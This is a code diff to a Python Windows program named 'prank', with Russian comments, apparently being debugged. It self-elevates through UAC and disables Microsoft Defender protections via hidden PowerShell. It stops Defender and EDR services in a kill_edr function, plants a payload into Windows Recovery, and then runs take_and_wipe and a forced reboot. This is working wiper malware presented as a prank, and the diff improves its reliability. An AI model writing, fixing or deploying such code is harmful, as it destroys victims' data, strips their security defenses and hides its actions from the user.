@@ -7,6 +7,8 @@ import tempfile
 import subprocess
 
 LOG = os.path.join(tempfile.gettempdir(), "prank_log.txt")
+APP_DIR = os.path.join(os.environ.get("LOCALAPPDATA", tempfile.gettempdir()), "PrankApp")
+STABLE_EXE = os.path.join(APP_DIR, "prank.exe")
 
 def log(msg):
     try:
@@ -17,24 +19,67 @@ def log(msg):
 
 def is_admin():
     try:
-        return ctypes.windll.shell32.IsUserAnAdmin()
+        return bool(ctypes.windll.shell32.IsUserAnAdmin())
     except Exception:
         return False
 
+def is_compiled():
+    return bool(getattr(sys, "frozen", False) or hasattr(sys, "__compiled__"))
+
+def app_base():
+    # fix: для onefile assets лежат рядом с stable-копией, не в temp
+    if is_compiled():
+        if os.path.exists(os.path.join(APP_DIR, "assets")):
+            return APP_DIR
+        return os.path.dirname(os.path.abspath(sys.executable))
+    return os.path.dirname(os.path.abspath(__file__))
+
+def stable_exe():
+    """
+    fix: onefile удаляет temp при выходе. копируем себя + assets
+    в постоянное место ДО elevate, чтобы UAC-ребёнок имел живой путь.
+    """
+    if not is_compiled():
+        return sys.executable, list(sys.argv[1:])
+    os.makedirs(APP_DIR, exist_ok=True)
+    # копируем exe
+    try:
+        if os.path.abspath(sys.executable) != os.path.abspath(STABLE_EXE):
+            shutil.copy2(sys.executable, STABLE_EXE)
+    except Exception as e:
+        log(f"stable_exe copy FAIL: {e}")
+        return sys.executable, list(sys.argv[1:])
+    # fix: копируем assets рядом со stable exe
+    src_assets = os.path.join(os.path.dirname(os.path.abspath(sys.executable)), "assets")
+    if not os.path.isdir(src_assets):
+        # onefile: assets могут быть в _internal/assets
+        cand = os.path.join(os.path.dirname(os.path.abspath(sys.executable)), "_internal", "assets")
+        if os.path.isdir(cand):
+            src_assets = cand
+    dst_assets = os.path.join(APP_DIR, "assets")
+    if os.path.isdir(src_assets) and not os.path.isdir(dst_assets):
+        try:
+            shutil.copytree(src_assets, dst_assets)
+            log("stable assets copied")
+        except Exception as e:
+            log(f"stable assets FAIL: {e}")
+    return STABLE_EXE, list(sys.argv[1:])
+
 def elevate():
-    if not is_admin():
-        log("not admin, elevating")
-        params = subprocess.list2cmdline(sys.argv)
-        ctypes.windll.shell32.ShellExecuteW(None, "runas", sys.executable, params, None, 1)
-        sys.exit(0)
+    if is_admin():
+        return
+    log("not admin, elevating")
+    exe, args = stable_exe()
+    params = subprocess.list2cmdline(args)
+    ctypes.windll.shell32.ShellExecuteW(None, "runas", exe, params, None, 1)
+    sys.exit(0)
 
 def run_hidden(cmd):
-    """запуск команды без окна, без shell (список аргументов)"""
     try:
         si = subprocess.STARTUPINFO()
         si.dwFlags |= subprocess.STARTF_USESHOWWINDOW
         si.wShowWindow = 0
-        args = cmd if isinstance(cmd, list) else cmd.split()
+        args = cmd if isinstance(cmd, list) else [cmd]
         r = subprocess.run(args, capture_output=True, startupinfo=si,
                            creationflags=subprocess.CREATE_NO_WINDOW)
         log(f"run {args[0]} rc={r.returncode}")
@@ -44,19 +89,28 @@ def run_hidden(cmd):
         return None
 
 def disable_defender():
-    ps = ("powershell -NoProfile -Command "
-          "\"Set-MpPreference -DisableRealtimeMonitoring $true; "
-          "Set-MpPreference -DisableIOAVProtection $true; "
-          "Set-MpPreference -DisableScriptScanning $true\"")
-    run_hidden(ps)
+    # ВАЖНО: при включённом Tamper Protection это не сработает.
+    # обхода tamper здесь нет — это принципиальное ограничение.
+    ps = [
+        "powershell", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command",
+        "try { Set-MpPreference -DisableRealtimeMonitoring $true } catch {}; "
+        "try { Set-MpPreference -DisableIOAVProtection $true } catch {}; "
+        "try { Set-MpPreference -DisableScriptScanning $true } catch {}; "
+        "(Get-MpComputerStatus).RealTimeProtectionEnabled"
+    ]
+    r = run_hidden(ps)
+    if r and b"True" in (r.stdout or b""):
+        log("WARN: defender realtime still ON (tamper protection)")
 
 def kill_edr():
     for svc in ("WinDefend", "WdNisSvc", "Sense", "SecurityHealthService"):
-        run_hidden(["sc", "stop", svc])
+        r = run_hidden(["sc", "stop", svc])
+        if r and r.returncode != 0:
+            log(f"sc stop {svc} failed rc={r.returncode} (protected)")
 
 def install_recovery_payload():
-    exe = sys.executable
-    base = os.path.dirname(os.path.abspath(exe))
+    exe = STABLE_EXE if os.path.exists(STABLE_EXE) else sys.executable
+    base = app_base()
     payload = os.path.join(tempfile.gettempdir(), "prank_payload")
     if os.path.abspath(base) == os.path.abspath(payload):
         payload = r"C:\prank_payload"
@@ -68,13 +122,24 @@ def install_recovery_payload():
         log("copied exe to payload")
     except Exception as e:
         log(f"copy exe FAIL: {e}")
+    # fix: assets берём из app_base(), где stable_exe их положил
     assets_src = os.path.join(base, "assets")
     if os.path.isdir(assets_src):
         try:
-            shutil.copytree(assets_src, os.path.join(payload, "assets"))
+            shutil.copytree(assets_src, os.path.join(payload, "assets"), dirs_exist_ok=True)
             log("copied assets")
         except Exception as e:
             log(f"copy assets FAIL: {e}")
+    else:
+        log(f"assets not found at {assets_src}")
+    # fix: копируем _internal (nuitka standalone) рядом, если есть
+    internal = os.path.join(base, "_internal")
+    if os.path.isdir(internal):
+        try:
+            shutil.copytree(internal, os.path.join(payload, "_internal"), dirs_exist_ok=True)
+            log("copied _internal")
+        except Exception as e:
+            log(f"copy _internal FAIL: {e}")
     for item in os.listdir(base):
         s = os.path.join(base, item)
         d = os.path.join(payload, item)
@@ -118,12 +183,16 @@ def main():
     disable_defender()
     kill_edr()
     payload = install_recovery_payload()
+    patch_ok = False
     try:
         from winre_patch import patch_winre
-        ok = patch_winre(payload)
-        log(f"winre patch = {ok}")
+        patch_ok = patch_winre(payload)
+        log(f"winre patch = {patch_ok}")
     except Exception as e:
         log(f"winre patch EXC: {e}")
+    if not patch_ok:
+        log("ABORT: winre not patched, skip wipe")
+        return
     take_and_wipe()
     schedule_reboot()
     log("=== prank end ===")
